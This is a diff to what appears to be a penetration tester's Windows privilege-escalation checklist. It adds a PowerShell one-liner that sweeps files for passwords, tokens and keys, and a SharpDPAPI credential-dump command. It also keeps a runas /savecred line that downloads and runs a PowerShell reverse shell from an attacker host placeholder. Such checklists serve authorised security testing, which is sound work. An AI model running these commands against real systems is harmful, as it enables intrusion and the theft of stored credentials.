@@ -114,6 +114,14 @@ Get-SmbShareAccess -Name <SHARENAME>`,
         chapter: "2. Escalation path: sensitive files & credentials",
         checks: [
             {
+                title: "Search for credentials, tokens, passwords",
+                description: "Search for credentials, tokens, passwords, and other sensitive information in files and directories",
+                code: `# 1. one-liner to check for sensitive content - recursively
+$x='\\\\(\\.git|node_modules|vendor|dist|build|\\.venv|venv|__pycache__|\\.idea)\\\\'; $p='(password|passwd|pwd|passphrase|db_(host|name|user|pass|port)|conn(ection)?(_?string)?|secret[_-]?access[_-]?key|access[_-]?key([_-]?id)?|api[_-]?key|app[_-]?key|secret[_-]?key|encryption[_-]?key|signing[_-]?(secret|key)|client[_-]?secret|private[_-]?key|auth[_-]?token|access[_-]?token|refresh[_-]?token|bearer|secret|token|credentials?|auth|username|login)([^a-z0-9\\s]?\\s*[:=]|[^a-z0-9\\s]\\s*,)|[a-z][a-z0-9+.-]*://[^/\\s]+:[^@\\s]+@'; Get-ChildItem -Recurse -Force -Directory -Filter .git -EA 0 | %{ ".git directory found in \`"$($_.Parent.FullName)\`"" }; Get-ChildItem -Recurse -Force -File -EA 0 | ?{ $_.FullName -notmatch $x -and $_.Name -notmatch '\\.(min\\.js|map|lock|svg|exe|dll|pdb|png|jpe?g|gif|ico|pdf|zip|gz|7z|woff2?|ttf|eot|class|jar|so|dylib|pyc|bin|mp[34])$' -and $_.Length -lt 5MB } | Select-String -Pattern $p -EA 0 | %{ $s="$($_.Path):$($_.LineNumber):$($_.Line.Trim())"; $s.Substring(0,[Math]::Min(200,$s.Length)) }
+`,
+                code_language: powershell,
+            },
+            {
                 title: "Search for sensitive filenames, keywords and extensions",
                 description: "Search for sensitive files",
                 code: `# 1. check common user-specific locations for sensitive files
@@ -960,9 +968,12 @@ whoami /priv
                 code: `# 1. Check if there are any credentials saved
 cmdkey /list
 
-# 2. If so, impersonate and execute commands under that user
+# 2A. If so, impersonate and execute commands under that user
 # '/savecred' tells to impersonate the user 'ACCESS\\Administrator'
-C:\\Windows\\System32\\runas.exe /savecred /user:ACCESS\\Administrator "C:\\Windows\\System32\\cmd.exe /c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}"`,
+C:\\Windows\\System32\\runas.exe /savecred /user:ACCESS\\Administrator "C:\\Windows\\System32\\cmd.exe /c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}"
+
+# 2B alternative: utilize sharpdpapi.exe
+.\\sharpdpapi credentials /password:"{{PASSWORD}}"`,
                 code_language: powershell,
             },
             {
